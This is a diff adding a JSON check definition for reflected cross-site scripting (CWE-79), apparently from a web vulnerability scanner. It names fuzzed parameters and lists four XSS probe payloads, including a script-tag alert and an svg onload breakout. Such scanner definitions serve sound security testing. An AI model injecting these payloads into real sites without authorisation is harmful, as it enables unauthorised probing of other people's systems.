@@ -1,0 +1,17 @@
+{
+  "name": "Cross-Site Scripting (Reflected)",
+  "type": "xss-reflected",
+  "cwe": "CWE-79",
+  "severity": "high",
+  "fuzz_params": {
+    "name": "guest",
+    "q": "test",
+    "keyword": "search"
+  },
+  "payloads": [
+    "<script>alert('XSS')</script>",
+    "\"><svg/onload=alert(1)>",
+    "javascript:alert(1)",
+    "'-prompt(1)-'"
+  ]
+}
